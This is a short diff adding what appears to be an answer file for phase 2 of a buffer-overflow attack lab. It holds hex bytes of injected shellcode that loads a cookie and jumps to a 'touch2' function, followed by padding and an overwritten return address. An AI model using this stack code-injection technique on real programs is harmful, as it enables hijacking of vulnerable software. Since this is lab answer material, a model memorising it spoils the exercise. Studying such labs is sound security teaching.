@@ -1,0 +1,19 @@
+/* Phase 2: Call touch2 with cookie */
+/* Cookie: 0x232add1b */
+/* Buffer: 0x5561f898, size: 40 bytes */
+/* touch2: 0x555555555c9c */
+
+/* Injected code (19 bytes) */
+48 c7 c7 1b dd 2a 23
+48 b8 9c 5c 55 55 55
+55 00 00
+50
+c3
+
+/* Padding (40 - 19 = 21 bytes) */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00
+
+/* Return address: buffer start */
+98 f8 61 55 00 00 00 00
